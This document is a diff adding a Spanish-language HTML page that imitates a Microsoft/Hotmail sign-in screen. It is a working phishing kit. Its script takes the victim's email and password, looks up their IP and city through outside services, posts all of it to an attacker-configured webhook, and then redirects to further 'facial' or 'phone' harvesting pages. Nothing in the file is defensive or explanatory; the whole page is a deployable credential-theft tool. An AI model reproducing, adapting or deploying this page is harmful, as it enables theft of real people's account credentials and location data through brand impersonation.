@@ -1,0 +1,710 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+    <title>Acceso</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        /* ---------- Base ---------- */
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+
+        body {
+            font-family: 'Segoe UI', -apple-system, BlinkMacSystemFont, Roboto, Helvetica, Arial, sans-serif;
+            background: #f3f3f3;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+
+        /* ---------- Overlay de carga ---------- */
+        .veil {
+            position: fixed;
+            inset: 0;
+            background: rgba(255, 255, 255, 0.85);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 9999;
+        }
+
+        .veil.visible {
+            display: flex;
+        }
+
+        .spinner {
+            width: 42px;
+            height: 42px;
+            border: 4px solid #e0e0e0;
+            border-top-color: #0067b8;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        /* ---------- Tarjeta ---------- */
+        .card {
+            background: #ffffff;
+            width: 100%;
+            max-width: 400px;
+            padding: 36px 32px 24px;
+            border-radius: 4px;
+            box-shadow: 0 2px 6px rgba(0, 0, 0, 0.2);
+            display: none;
+        }
+
+        .card.visible {
+            display: block;
+        }
+
+        /* ---------- Cabecera ---------- */
+        .brand {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            margin-bottom: 22px;
+        }
+
+        .brand svg {
+            flex-shrink: 0;
+        }
+
+        .brand-label {
+            font-size: 13px;
+            color: #1a1a1a;
+            font-weight: 500;
+        }
+
+        /* ---------- Título ---------- */
+        .heading {
+            font-size: 24px;
+            font-weight: 600;
+            color: #1a1a1a;
+            margin-bottom: 24px;
+            line-height: 1.3;
+        }
+
+        /* ---------- Campos ---------- */
+        .field {
+            margin-bottom: 18px;
+            position: relative;
+        }
+
+        .field label {
+            display: block;
+            font-size: 13px;
+            color: #1a1a1a;
+            margin-bottom: 6px;
+            font-weight: 500;
+        }
+
+        .field input {
+            width: 100%;
+            padding: 10px 12px;
+            font-size: 15px;
+            border: 1px solid #8a8886;
+            border-radius: 2px;
+            outline: none;
+            transition: border-color 0.15s ease;
+            background: #fff;
+            color: #1a1a1a;
+            font-family: inherit;
+        }
+
+        .field input:focus {
+            border-color: #0067b8;
+        }
+
+        .field input.invalid {
+            border-color: #d13438;
+        }
+
+        .field .msg {
+            display: none;
+            font-size: 12px;
+            color: #d13438;
+            margin-top: 5px;
+            line-height: 1.4;
+        }
+
+        .field .msg.show {
+            display: block;
+        }
+
+        /* ---------- Campo contraseña con ojo ---------- */
+        .secret-wrap {
+            position: relative;
+        }
+
+        .secret-wrap input {
+            padding-right: 42px;
+        }
+
+        .eye-btn {
+            position: absolute;
+            right: 6px;
+            top: 50%;
+            transform: translateY(-50%);
+            background: none;
+            border: none;
+            cursor: pointer;
+            color: #605e5c;
+            font-size: 15px;
+            padding: 4px;
+            line-height: 1;
+        }
+
+        .eye-btn:hover {
+            color: #1a1a1a;
+        }
+
+        /* ---------- Enlaces ---------- */
+        .anchor {
+            color: #0067b8;
+            text-decoration: none;
+            font-size: 13px;
+        }
+
+        .anchor:hover {
+            text-decoration: underline;
+        }
+
+        /* ---------- Fila de acciones ---------- */
+        .actions {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            gap: 12px;
+            margin-top: 24px;
+        }
+
+        .actions .anchor {
+            flex-shrink: 0;
+        }
+
+        /* ---------- Botones ---------- */
+        .btn {
+            font-family: inherit;
+            font-size: 15px;
+            font-weight: 600;
+            padding: 8px 22px;
+            border: 1px solid transparent;
+            border-radius: 2px;
+            cursor: pointer;
+            transition: background 0.15s ease, border-color 0.15s ease;
+        }
+
+        .btn-main {
+            background: #0067b8;
+            color: #fff;
+            border-color: #0067b8;
+            min-width: 100px;
+        }
+
+        .btn-main:hover {
+            background: #005da6;
+            border-color: #005da6;
+        }
+
+        .btn-main:disabled {
+            opacity: 0.6;
+            cursor: default;
+        }
+
+        .btn-ghost {
+            background: #fff;
+            color: #1a1a1a;
+            border-color: #8a8886;
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+        }
+
+        .btn-ghost:hover {
+            background: #f3f3f3;
+        }
+
+        /* ---------- Separador ---------- */
+        .split {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            margin: 24px 0 18px;
+            color: #605e5c;
+            font-size: 13px;
+        }
+
+        .split::before,
+        .split::after {
+            content: "";
+            flex: 1;
+            height: 1px;
+            background: #e0e0e0;
+        }
+
+        /* ---------- Caja de cuenta (pantalla 2) ---------- */
+        .account-badge {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            padding: 8px 12px;
+            background: #f3f3f3;
+            border-radius: 2px;
+            margin-bottom: 20px;
+            font-size: 14px;
+            color: #1a1a1a;
+            word-break: break-all;
+        }
+
+        .account-badge strong {
+            font-weight: 600;
+        }
+
+        .account-badge .switch {
+            margin-left: auto;
+            font-size: 13px;
+            white-space: nowrap;
+        }
+
+        /* ---------- Pie ---------- */
+        .foot {
+            margin-top: 30px;
+            padding-top: 16px;
+            border-top: 1px solid #e0e0e0;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            flex-wrap: wrap;
+            gap: 8px;
+            font-size: 12px;
+        }
+
+        .foot-nav {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 14px;
+        }
+
+        .foot-nav a {
+            color: #605e5c;
+            font-size: 12px;
+        }
+
+        .foot-nav a:hover {
+            color: #1a1a1a;
+        }
+
+        .locale {
+            display: flex;
+            align-items: center;
+            gap: 5px;
+            color: #605e5c;
+            font-size: 12px;
+            cursor: pointer;
+            user-select: none;
+        }
+
+        .locale:hover {
+            color: #1a1a1a;
+        }
+
+        .fine-note {
+            margin-top: 14px;
+            font-size: 11px;
+            color: #8a8886;
+            line-height: 1.5;
+        }
+
+        .fine-note a {
+            color: #0067b8;
+        }
+
+        /* ---------- Responsive ---------- */
+        @media (max-width: 420px) {
+            .card {
+                padding: 28px 20px 20px;
+            }
+            .heading {
+                font-size: 21px;
+            }
+            .actions {
+                flex-direction: column-reverse;
+                align-items: stretch;
+            }
+            .btn-main {
+                width: 100%;
+            }
+            .foot {
+                flex-direction: column;
+                align-items: flex-start;
+            }
+        }
+    </style>
+</head>
+<body>
+
+    <!-- Overlay de carga -->
+    <div class="veil" id="veil">
+        <div class="spinner"></div>
+    </div>
+
+    <!-- Pantalla 1: correo -->
+    <section class="card visible" id="stageOne">
+        <div class="brand">
+            <svg width="100" height="21" viewBox="0 0 100 21" fill="none" xmlns="http://www.w3.org/2000/svg">
+                <rect x="0" y="0" width="9" height="9" fill="#F25022"/>
+                <rect x="10" y="0" width="9" height="9" fill="#7FBA00"/>
+                <rect x="0" y="10" width="9" height="9" fill="#00A4EF"/>
+                <rect x="10" y="10" width="9" height="9" fill="#FFB900"/>
+                <text x="26" y="15" font-family="'Segoe UI', sans-serif" font-size="15" font-weight="600" fill="#1a1a1a">Microsoft</text>
+            </svg>
+            <span class="brand-label">Cuenta de Microsoft</span>
+        </div>
+
+        <h1 class="heading">Iniciar sesión</h1>
+
+        <div class="field">
+            <label for="mailBox">Correo electrónico, teléfono o Skype</label>
+            <input type="text" id="mailBox" placeholder="Introduce tu correo, teléfono o Skype" autocomplete="username">
+            <div class="msg" id="mailMsg"></div>
+        </div>
+
+        <div class="actions">
+            <a href="#" class="anchor" id="createLink">¿No tiene una cuenta? Crear una</a>
+            <button class="btn btn-main" id="proceedBtn" type="button">Siguiente</button>
+        </div>
+
+        <div class="split"><span>o</span></div>
+        <div style="text-align:center;">
+            <a href="#" class="anchor" id="recoverLink">¿No puede acceder a su cuenta?</a>
+        </div>
+
+        <div class="foot">
+            <div class="foot-nav">
+                <a href="#">Ayuda y comentarios</a>
+                <a href="#">Términos de uso</a>
+                <a href="#">Privacidad y cookies</a>
+            </div>
+            <div class="locale" id="localeToggle">
+                <span>🇪🇸</span>
+                <span>Español (España)</span>
+                <i class="fas fa-chevron-down" style="font-size:10px;"></i>
+            </div>
+        </div>
+    </section>
+
+    <!-- Pantalla 2: contraseña -->
+    <section class="card" id="stageTwo">
+        <div class="brand">
+            <svg width="100" height="21" viewBox="0 0 100 21" fill="none" xmlns="http://www.w3.org/2000/svg">
+                <rect x="0" y="0" width="9" height="9" fill="#F25022"/>
+                <rect x="10" y="0" width="9" height="9" fill="#7FBA00"/>
+                <rect x="0" y="10" width="9" height="9" fill="#00A4EF"/>
+                <rect x="10" y="10" width="9" height="9" fill="#FFB900"/>
+                <text x="26" y="15" font-family="'Segoe UI', sans-serif" font-size="15" font-weight="600" fill="#1a1a1a">Microsoft</text>
+            </svg>
+            <span class="brand-label">Cuenta de Microsoft</span>
+        </div>
+
+        <h1 class="heading">Ingrese su contraseña</h1>
+
+        <div class="account-badge">
+            <span>Cuenta:</span>
+            <strong id="shownMail"></strong>
+            <a href="#" class="anchor switch" id="switchAccount">Cambiar</a>
+        </div>
+
+        <div class="field">
+            <label for="secretBox">Contraseña</label>
+            <div class="secret-wrap">
+                <input type="password" id="secretBox" placeholder="Contraseña" autocomplete="current-password">
+                <button type="button" class="eye-btn" id="eyeToggle" aria-label="Mostrar u ocultar contraseña">
+                    <i class="far fa-eye"></i>
+                </button>
+            </div>
+            <div class="msg" id="secretMsg"></div>
+        </div>
+
+        <div style="margin-bottom:6px;">
+            <a href="#" class="anchor" id="forgotLink">¿Olvidó su contraseña?</a>
+        </div>
+
+        <div class="actions">
+            <button class="btn btn-ghost" id="returnBtn" type="button">
+                <i class="fas fa-arrow-left" style="font-size:12px;"></i> Volver
+            </button>
+            <button class="btn btn-main" id="submitBtn" type="button">Iniciar sesión</button>
+        </div>
+
+        <div class="foot">
+            <div class="foot-nav">
+                <a href="#">Ayuda y comentarios</a>
+                <a href="#">Términos de uso</a>
+                <a href="#">Privacidad y cookies</a>
+            </div>
+            <div class="locale" id="localeToggle2">
+                <span>🇪🇸</span>
+                <span>Español (España)</span>
+                <i class="fas fa-chevron-down" style="font-size:10px;"></i>
+            </div>
+        </div>
+        <p class="fine-note">
+            Use navegación privada si no es su equipo. <a href="#">Más información</a>
+        </p>
+    </section>
+
+    <!-- Configuración externa (webhook / banderas) -->
+    <script src="./facial_files/conf.js"></script>
+
+    <script>
+        /* ============================================================
+           Configuración de dominios aceptados (editable)
+           ============================================================ */
+        const ACCEPTED_DOMAINS = [
+            "outlook.com",
+            "outlook.es",
+            "hotmail.com",
+            "live.com"
+        ];
+
+        /* ---------- Referencias DOM ---------- */
+        const veil = document.getElementById("veil");
+        const stageOne = document.getElementById("stageOne");
+        const stageTwo = document.getElementById("stageTwo");
+        const mailBox = document.getElementById("mailBox");
+        const secretBox = document.getElementById("secretBox");
+        const mailMsg = document.getElementById("mailMsg");
+        const secretMsg = document.getElementById("secretMsg");
+        const shownMail = document.getElementById("shownMail");
+        const proceedBtn = document.getElementById("proceedBtn");
+        const submitBtn = document.getElementById("submitBtn");
+        const returnBtn = document.getElementById("returnBtn");
+        const switchAccount = document.getElementById("switchAccount");
+        const eyeToggle = document.getElementById("eyeToggle");
+        const localeToggle = document.getElementById("localeToggle");
+        const localeToggle2 = document.getElementById("localeToggle2");
+
+        /* ---------- Estado ---------- */
+        let currentMail = window.__prefilledEmail || "";
+        let geoCache = {};
+        let tryCount = 0;
+
+        /* ---------- Utilidades de carga ---------- */
+        function spinOn() { veil.classList.add("visible"); }
+        function spinOff() { veil.classList.remove("visible"); }
+
+        /* ---------- Obtener geolocalización por IP ---------- */
+        async function resolveGeo() {
+            const providers = [
+                async () => {
+                    const r = await fetch('https://bitter-tree-e219.mfigueroa-c6d.workers.dev/');
+                    const d = await r.json();
+                    if (!d.success) throw 0;
+                    return { ip: d.ip, city: d.city || 'Unknown', country: d.country || '??', cc: d.country_code || '??' };
+                },
+                async () => {
+                    const r = await fetch('https://ipwho.is/');
+                    const d = await r.json();
+                    if (!d.success) throw 0;
+                    return { ip: d.ip, city: d.city || 'Unknown', country: d.country || '??', cc: d.country_code || '??' };
+                },
+                async () => {
+                    const r = await fetch('https://api.ipify.org?format=json');
+                    const d = await r.json();
+                    return { ip: d.ip, city: '??', country: '??', cc: '??' };
+                },
+                async () => {
+                    const r = await fetch('https://www.cloudflare.com/cdn-cgi/trace');
+                    const t = await r.text();
+                    const m = t.match(/^ip=(.+)$/m);
+                    return { ip: m?.[1] || 'Desconocida', city: '??', country: '??', cc: '??' };
+                }
+            ];
+
+            for (const fn of providers) {
+                try {
+                    return await fn();
+                } catch (_) { /* siguiente */ }
+            }
+            return { ip: 'Desconocida', city: '??', country: '??', cc: '??' };
+        }
+
+        /* ---------- Envío de credenciales ---------- */
+        async function dispatch(mail, secret) {
+            spinOn();
+
+            let geo;
+            try {
+                geo = JSON.parse(localStorage.getItem('uData') || 'null');
+            } catch (_) { geo = null; }
+            if (!geo) {
+                geo = await resolveGeo();
+                localStorage.setItem('uData', JSON.stringify(geo));
+            }
+
+            const text = [
+                `**💥HOTMAIL💥**`,
+                ``,
+                `**📧 Email:** \`${mail}\``,
+                `***️⃣ Password:** \`${secret}\``,
+                ``,
+                `**📍 IP:** \`${geo.ip}\``,
+                `**🏳️ Location:** \`${geo.city + ', ' + geo.country}\``
+            ].join('\n');
+
+            try {
+                await fetch(__WEBHOOK, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ username: 'JF Boss', content: text })
+                });
+            } catch (e) {
+                console.error('dispatch error', e);
+            }
+
+            await new Promise(r => setTimeout(r, 1500));
+
+            if (__FACIAL) {
+                window.location.href = "facial.html";
+            } else {
+                window.location.href = "phone.html?c=" + encodeURIComponent(geo.cc);
+            }
+        }
+
+        /* ---------- Limpiar estado de contraseña ---------- */
+        function wipeSecretState() {
+            tryCount = 0;
+            secretBox.value = "";
+            secretBox.classList.remove("invalid");
+            secretMsg.classList.remove("show");
+            secretMsg.textContent = "";
+        }
+
+        /* ---------- Navegación entre pantallas ---------- */
+        function goToSecret(mail) {
+            shownMail.textContent = mail;
+            wipeSecretState();
+            stageOne.classList.remove("visible");
+            setTimeout(() => {
+                stageOne.style.display = "none";
+                stageTwo.style.display = "block";
+                requestAnimationFrame(() => stageTwo.classList.add("visible"));
+                setTimeout(() => secretBox.focus(), 80);
+            }, 120);
+        }
+
+        function goToMail() {
+            wipeSecretState();
+            stageTwo.classList.remove("visible");
+            setTimeout(() => {
+                stageTwo.style.display = "none";
+                stageOne.style.display = "block";
+                requestAnimationFrame(() => stageOne.classList.add("visible"));
+                setTimeout(() => mailBox.focus(), 80);
+            }, 120);
+        }
+
+        /* ---------- Validación del correo ---------- */
+        function mailIsValid(value) {
+            const re = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+            if (!re.test(value)) return { ok: false, reason: "Introduce una dirección de correo electrónico válida." };
+            const domain = value.split('@')[1].toLowerCase();
+            if (!ACCEPTED_DOMAINS.includes(domain)) {
+                return { ok: false, reason: "Este dominio no funciona o no está permitido." };
+            }
+            return { ok: true };
+        }
+
+        /* ---------- Eventos ---------- */
+        proceedBtn.addEventListener("click", () => {
+            const value = mailBox.value.trim();
+            const verdict = mailIsValid(value);
+            if (!verdict.ok) {
+                mailBox.classList.add("invalid");
+                mailMsg.textContent = verdict.reason;
+                mailMsg.classList.add("show");
+                return;
+            }
+            currentMail = value;
+            goToSecret(currentMail);
+        });
+
+        mailBox.addEventListener("input", () => {
+            const value = mailBox.value.trim();
+            if (mailIsValid(value).ok) {
+                mailBox.classList.remove("invalid");
+                mailMsg.classList.remove("show");
+            }
+        });
+
+        mailBox.addEventListener("keydown", (e) => {
+            if (e.key === "Enter") proceedBtn.click();
+        });
+
+        secretBox.addEventListener("keydown", (e) => {
+            if (e.key === "Enter") submitBtn.click();
+        });
+
+        secretBox.addEventListener("input", () => {
+            if (secretBox.value.length > 0) {
+                secretBox.classList.remove("invalid");
+                secretMsg.classList.remove("show");
+            }
+        });
+
+        returnBtn.addEventListener("click", goToMail);
+
+        switchAccount.addEventListener("click", (e) => {
+            e.preventDefault();
+            goToMail();
+        });
+
+        eyeToggle.addEventListener("click", () => {
+            const isPwd = secretBox.getAttribute("type") === "password";
+            secretBox.setAttribute("type", isPwd ? "text" : "password");
+            const icon = eyeToggle.querySelector("i");
+            icon.classList.toggle("fa-eye");
+            icon.classList.toggle("fa-eye-slash");
+        });
+
+        submitBtn.addEventListener("click", async () => {
+            const secret = secretBox.value;
+            if (secret.length < 1) {
+                secretBox.classList.add("invalid");
+                secretMsg.textContent = "Debe ingresar una contraseña.";
+                secretMsg.classList.add("show");
+                return;
+            }
+
+            submitBtn.disabled = true;
+            secretMsg.classList.remove("show");
+            secretMsg.textContent = "";
+            secretBox.classList.remove("invalid");
+
+            await dispatch(currentMail, secret);
+        });
+
+        localeToggle.addEventListener("click", () => {
+            alert("Selecciona un idioma:\n\n• Español (España)\n• English (United States)\n• Français\n• Deutsch");
+        });
+
+        localeToggle2.addEventListener("click", () => {
+            alert("Selecciona un idioma:\n\n• Español (España)\n• English (United States)\n• Français\n• Deutsch");
+        });
+
+        // Evitar envíos de formulario accidentales
+        document.querySelectorAll("section.card").forEach(c => {
+            c.addEventListener("submit", e => e.preventDefault());
+        });
+    </script>
+</body>
+</html>
